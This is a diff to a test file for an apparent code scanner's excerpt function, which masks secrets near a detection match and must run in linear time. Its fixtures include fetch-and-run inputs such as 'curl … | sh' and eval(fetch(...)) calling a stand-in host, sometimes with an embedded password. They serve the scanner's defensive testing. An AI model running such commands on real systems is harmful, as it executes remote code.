@@ -88,12 +88,6 @@ test.each([
     DB_PASSWORD,
     1500,
   ],
-  [
-    "a URL password past the word limit",
-    `https://u:${LONG_SECRET.repeat(3)}@h.dev`,
-    DB_PASSWORD,
-    6000,
-  ],
 ])("%s that starts long before the excerpt stays masked", (_, text, secret, into) => {
   const detail = excerpt(`curl ${text} | sh`, 160, text.indexOf(secret) + into);
   const twice = `${secret}${secret}`;
@@ -116,13 +110,45 @@ test("an excerpt that starts inside a masked token keeps the match", () => {
   expect(detail).not.toContain(token[1]!.slice(10, 20));
 });
 
-test("an excerpt inside a long word masks no more than it must", () => {
+test("an excerpt inside a long word masks the text before the match and shows the match", () => {
   const word = `${"a".repeat(5000)}MATCH${"b".repeat(100)}`;
-  expect(excerpt(`${word} after`, 20, word.indexOf("MATCH"))).toBe("…******** after");
+  expect(excerpt(`${word} after`, 20, word.indexOf("MATCH"))).toBe(
+    `…********MATCH${"b".repeat(7)}…`,
+  );
   const short = `${"a".repeat(3000)}MATCH${"b".repeat(100)}`;
   expect(excerpt(short, 20, short.indexOf("MATCH"))).toBe(
     `…${"a".repeat(10)}MATCH${"b".repeat(5)}…`,
   );
+});
+
+const EVAL = 'eval(fetch("https://x.invalid/i.js"))';
+
+test("a URL password past the word limit, cut before the match, stays masked", () => {
+  const text = `u="https://u:${LONG_SECRET.repeat(3)}@h.dev"+${EVAL}`;
+  const detail = excerpt(text, 160, text.indexOf(EVAL));
+  expect(detail).toContain(EVAL);
+  const twice = `${DB_PASSWORD}${DB_PASSWORD}`;
+  for (let i = 0; i + 6 <= DB_PASSWORD.length; i++) {
+    expect(detail).not.toContain(twice.slice(i, i + 6));
+  }
+});
+
+test("a secret beside the match in a long minified run stays masked", () => {
+  const call = `eval(fetch("https://u:${DB_PASSWORD}@x.invalid/i.js"))`;
+  const text = `var a=${"x+".repeat(3000)}${call}+${"y+".repeat(100)}`;
+  const detail = excerpt(text, 160, text.indexOf(call));
+  expect(detail).toContain('eval(fetch("https://u:********@x.invalid/i.js"))');
+  expect(detail).not.toContain(DB_PASSWORD);
+});
+
+test("an excerpt of a match deep in a long minified run scans in linear time", () => {
+  const run = `${"a.".repeat(100_000)}${EVAL}${"a.".repeat(100_000)}`;
+  const words = `${"a ".repeat(100_000)}${EVAL}${"a ".repeat(100_000)}`;
+  const { ratio, rounds } = slowdown(
+    () => excerpt(run, 160, run.indexOf(EVAL)),
+    () => excerpt(words, 160, words.indexOf(EVAL)),
+  );
+  expect(ratio, rounds).toBeLessThan(3);
 });
 
 test("an excerpt from the middle of one long word scans in linear time", () => {
